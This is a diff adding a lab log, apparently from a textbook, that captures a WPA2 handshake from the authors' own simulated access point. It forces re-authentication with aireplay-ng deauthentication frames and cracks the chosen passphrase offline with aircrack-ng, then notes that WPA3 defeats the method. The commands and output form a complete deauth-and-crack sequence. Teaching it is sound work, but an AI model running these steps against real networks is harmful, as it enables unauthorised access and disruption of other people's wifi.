@@ -1,0 +1,50 @@
+== Capture a 4-way handshake from our OWN AP, then crack our OWN PSK ==
+   (WPA2-PSK, passphrase set by us: labpass123)
+
+[wifi_ap: wpa2 AP 'lab-wpa2' on wlan0, channel 6]
+[AP BSSID = 02:00:00:00:00:00, SSID = lab-wpa2, channel 6]
+[wifi_monitor: mon0 on phy0]
+$ iw dev mon0 info
+Interface mon0
+	ifindex 7
+	wdev 0x2
+	addr 02:00:00:00:00:00
+	type monitor
+	wiphy 0
+	txpower 20.00 dBm
+
+$ airodump-ng -c 6 --bssid 02:00:00:00:00:00 -w cap mon0   (background, 25s)
+[wifi_sta: wlan1 associated to 'lab-wpa2' (wpa2)]
+[STA = 02:00:00:00:01:00 associated -> handshake should be on the air]
+$ aireplay-ng -0 3 -a 02:00:00:00:00:00 -c 02:00:00:00:01:00 mon0   (deauth to force re-handshake)
+17:55:38  Waiting for beacon frame (BSSID: 02:00:00:00:00:00) on channel -1
+17:55:38  Sending 64 directed DeAuth (code 7). STMAC: [02:00:00:00:01:00] [ 0| 0 ACKs]
+17:55:39  Sending 64 directed DeAuth (code 7). STMAC: [02:00:00:00:01:00] [ 0| 0 ACKs]
+17:55:39  Sending 64 directed DeAuth (code 7). STMAC: [02:00:00:00:01:00] [ 0| 0 ACKs]
+
+-- captured files --
+/tmp/wifi/cap-01.cap
+/tmp/wifi/cap-01.csv
+
+$ aircrack-ng /tmp/wifi/cap-01.cap   (does the capture contain a handshake?)
+Reading packets, please wait...
+Opening /tmp/wifi/cap-01.cap
+[0KRead 651 packets.
+
+   #  BSSID              ESSID                     Encryption
+
+   1  02:00:00:00:00:00  lab-wpa2                  WPA (1 handshake)
+
+Choosing first network as target.
+
+Reading packets, please wait...
+Opening /tmp/wifi/cap-01.cap
+
+$ aircrack-ng -w words.txt -b 02:00:00:00:00:00 /tmp/wifi/cap-01.cap   (crack OUR OWN PSK)
+[2J[2;32HAircrack-ng 1.7 [3;0H[0J[4;7H[00:00:00] 6/6 keys tested (446.23 k/s) [6;7HTime left: --
+[8;24HCurrent passphrase: labpass123                 
+[8;27H[2KKEY FOUND! [ labpass123 ]
+[11B[8;27H[2KKEY FOUND! [ labpass123 ]
+
+NOTE: SAE (WPA3) would defeat this - a captured SAE exchange is not
+      offline-crackable (see Chapter 18.10.6).
